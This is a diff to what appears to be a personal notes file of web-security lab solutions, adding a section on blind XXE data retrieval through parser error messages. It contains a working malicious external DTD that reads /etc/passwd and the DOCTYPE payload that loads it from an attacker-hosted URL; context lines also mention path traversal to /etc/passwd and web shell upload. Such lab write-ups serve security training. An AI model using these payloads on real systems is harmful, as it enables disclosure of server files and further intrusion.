@@ -165,6 +165,27 @@ filename=/etc/passwd
 
 ---
 
+### Exploiting blind XXE to retrieve data via error messages
+
+**Methodology:** Host an external DTD that reads a file into a parameter entity, then references it in an invalid path so the file contents leak inside the parser's error message. Load the DTD from the vulnerable XML via a parameter entity.
+
+**Payload(s):**
+
+Malicious DTD hosted on exploit server:
+```
+<!ENTITY % file SYSTEM "file:///etc/passwd">
+<!ENTITY % eval "<!ENTITY &#x25; exfil SYSTEM 'file:///invalid/%file;'>">
+%eval;
+%exfil;
+```
+
+Injected into the stock-check XML to load the DTD:
+```
+<!DOCTYPE foo [<!ENTITY % xxe SYSTEM "YOUR-DTD-URL"> %xxe;]>
+```
+
+---
+
 ## File upload vulnerabilities
 
 ### Remote code execution via polyglot web shell upload
